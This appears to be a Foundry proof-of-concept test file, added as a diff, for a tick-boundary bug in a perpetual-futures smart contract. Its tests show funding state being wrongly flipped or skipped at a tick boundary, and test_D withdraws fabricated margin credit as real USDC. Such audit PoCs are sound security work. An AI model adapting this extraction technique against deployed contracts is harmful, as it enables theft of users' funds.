@@ -1,0 +1,192 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+contract TickXOff is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    uint256 constant TICKS_SLOT = 6;
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), amt);
+    }
+
+    function tickOpp(int24 tick) internal view returns (int256) {
+        return int256(uint256(vm.load(address(perp), keccak256(abi.encode(int256(tick), TICKS_SLOT)))));
+    }
+
+    function curTick() internal view returns (int24 t) {
+        (t,,,) = perp.poolState();
+    }
+
+    function _openMaker(address who, uint128 margin, int24 lo, int24 hi, uint128 liq) internal returns (uint256) {
+        fund(who, margin);
+        vm.prank(who);
+        return perp.openMaker(
+            OpenMakerParams({
+                holder: who, margin: margin, tickLower: lo, tickUpper: hi, liquidity: liq,
+                maxAmt0In: type(uint256).max, maxAmt1In: type(uint256).max
+            })
+        );
+    }
+
+    function _taker(address who, uint128 margin, int256 perpDelta) internal returns (uint256) {
+        fund(who, margin);
+        vm.prank(who);
+        return perp.openTaker(
+            OpenTakerParams({holder: who, margin: margin, perpDelta: perpDelta, amt1Limit: perpDelta > 0 ? type(uint256).max : 0})
+        );
+    }
+
+    function probe(int256 mag) external returns (int24) {
+        _taker(address(uint160(0xdead)), 500_000e6, -mag);
+        return curTick();
+    }
+
+    function _findDelta(int24 target) internal returns (int256) {
+        int256 lo = 1e3;
+        int256 hi = 5e7;
+        for (uint256 i = 0; i < 80; i++) {
+            int256 mid = (lo + hi) / 2;
+            uint256 snap = vm.snapshotState();
+            int24 got;
+            try this.probe(mid) returns (int24 t) { got = t; } catch { got = type(int24).max; }
+            vm.revertToState(snap);
+            if (got == target) return -mid;
+            if (got == type(int24).max || got > target) { lo = mid + 1; } else { hi = mid - 1; }
+            if (lo > hi) break;
+        }
+        revert("no delta found");
+    }
+
+    function _setup() internal returns (int24 T, uint256 atkId) {
+        _openMaker(MAKER_1_OPENER, 2_000_000e6, 36870, 40950, 30_000_000_000);
+        _taker(TAKER_1_OPENER, 200_000e6, 2e6);
+        vm.warp(block.timestamp + 20 minutes);
+        perp.touch();
+        vm.warp(block.timestamp + 4000 days);
+        perp.touch();
+        (int24 t1,,,) = perp.poolState();
+        T = (t1 / 30) * 30 - 30;
+        atkId = _openMaker(MAKER_2_OPENER, 500_000e6, T, 40950, 5_000_000_000);
+    }
+
+    function test_A_tickFlippedWithoutCrossing() public {
+        (int24 T,) = _setup();
+        Cumulatives memory c = perp.cumulatives();
+        console2.log("global fundingX96/Q96 (USD per perp)");
+        console2.logInt(c.fundingX96 / int256(Q96));
+        console2.log("T");
+        console2.logInt(int256(T));
+        int256 vBefore = tickOpp(T);
+        console2.log("ticks[T].cumlFundingOppX96/Q96 BEFORE");
+        console2.logInt(vBefore / int256(Q96));
+
+        int256 delta = _findDelta(T);
+        console2.log("perpDelta");
+        console2.logInt(delta);
+        _taker(TAKER_2_OPENER, 500_000e6, delta);
+        console2.log("tick after downward swap");
+        console2.logInt(int256(curTick()));
+        assertEq(curTick(), T, "tick did not land on boundary");
+
+        int256 vAfter = tickOpp(T);
+        console2.log("ticks[T].cumlFundingOppX96/Q96 AFTER");
+        console2.logInt(vAfter / int256(Q96));
+
+        // BUG (PerpLogic.sol:988): the break is inclusive of endingTick, so ticks[T] is flipped
+        // even though the pool tick ended AT T and the price never went below sqrtP(T).
+        assertTrue(vAfter != vBefore, "expected the buggy over-flip of ticks[T]");
+    }
+
+    function test_C_missedFlipAtStartingTick() public {
+        (int24 T,) = _setup();
+        // land the pool tick exactly on the initialised boundary T
+        int256 delta = _findDelta(T);
+        _taker(TAKER_2_OPENER, 500_000e6, delta);
+        assertEq(curTick(), T);
+        int256 v1 = tickOpp(T);
+        // now swap further down, so the pool price genuinely crosses below sqrtP(T)
+        _taker(makeAddr("t3"), 500_000e6, -2e6);
+        console2.log("tick after 2nd downward swap");
+        console2.logInt(int256(curTick()));
+        assertLt(curTick(), T, "did not move below T");
+        int256 v2 = tickOpp(T);
+        console2.log("ticks[T] before / after crossing below T");
+        console2.logInt(v1 / int256(Q96));
+        console2.logInt(v2 / int256(Q96));
+        // BUG (PerpLogic.sol:982): the walk starts at startingTick-1, so ticks[T] is skipped
+        // even though the price genuinely crossed below sqrtP(T).
+        assertEq(v1, v2, "expected the buggy missed flip of ticks[T]");
+    }
+
+    function test_D_realUsdcExtraction() public {
+        (int24 T, uint256 atkId) = _setup();
+        uint128 marginAtOpen = perp.positions(atkId).margin;
+        uint256 balBefore = SafeTransferLib.balanceOf(USDC, MAKER_2_OPENER);
+        uint256 perpBalBefore = SafeTransferLib.balanceOf(USDC, address(perp));
+        SolvencyState memory sv0 = perp.solvencyState();
+
+        int256 deltaOn = _findDelta(T);
+        _taker(TAKER_2_OPENER, 500_000e6, deltaOn);
+        vm.prank(MAKER_2_OPENER);
+        perp.adjustMaker(AdjustMakerParams({posId: atkId, marginDelta: 0, liquidityDelta: -1, amt0Limit: 0, amt1Limit: 0}));
+        uint128 marginOn = perp.positions(atkId).margin;
+        int128 credit = int128(uint128(marginOn - marginAtOpen));
+        console2.log("credit booked into margin");
+        console2.logInt(credit);
+
+        // withdraw the fabricated credit as real USDC
+        vm.prank(MAKER_2_OPENER);
+        perp.adjustMaker(AdjustMakerParams({posId: atkId, marginDelta: -credit, liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0}));
+        uint256 balAfter = SafeTransferLib.balanceOf(USDC, MAKER_2_OPENER);
+        console2.log("attacker USDC withdrawn");
+        console2.log(balAfter - balBefore);
+        SolvencyState memory sv1 = perp.solvencyState();
+        console2.log("badDebt before/after", sv0.badDebt, sv1.badDebt);
+        console2.log("perp USDC before/after", perpBalBefore, SafeTransferLib.balanceOf(USDC, address(perp)));
+        assertGt(balAfter - balBefore, 100e6, "no meaningful USDC extracted");
+    }
+
+    function test_B_fabricatedFundingCredit() public {
+        (int24 T, uint256 atkId) = _setup();
+        uint128 marginAtOpen = perp.positions(atkId).margin;
+
+        uint256 snapA = vm.snapshotState();
+        int256 deltaOn = _findDelta(T);
+        _taker(TAKER_2_OPENER, 500_000e6, deltaOn);
+        vm.prank(MAKER_2_OPENER);
+        perp.adjustMaker(AdjustMakerParams({posId: atkId, marginDelta: 0, liquidityDelta: -1, amt0Limit: 0, amt1Limit: 0}));
+        uint128 marginOn = perp.positions(atkId).margin;
+        vm.revertToState(snapA);
+
+        int256 deltaOff = _findDelta(T + 1);
+        _taker(TAKER_2_OPENER, 500_000e6, deltaOff);
+        vm.prank(MAKER_2_OPENER);
+        perp.adjustMaker(AdjustMakerParams({posId: atkId, marginDelta: 0, liquidityDelta: -1, amt0Limit: 0, amt1Limit: 0}));
+        uint128 marginOff = perp.positions(atkId).margin;
+
+        console2.log("margin at open", marginAtOpen);
+        console2.log("margin tick==T", marginOn);
+        console2.log("margin tick==T+1", marginOff);
+        console2.log("fabricated credit (USDC 1e6)");
+        console2.logInt(int256(uint256(marginOn)) - int256(uint256(marginOff)));
+    }
+}
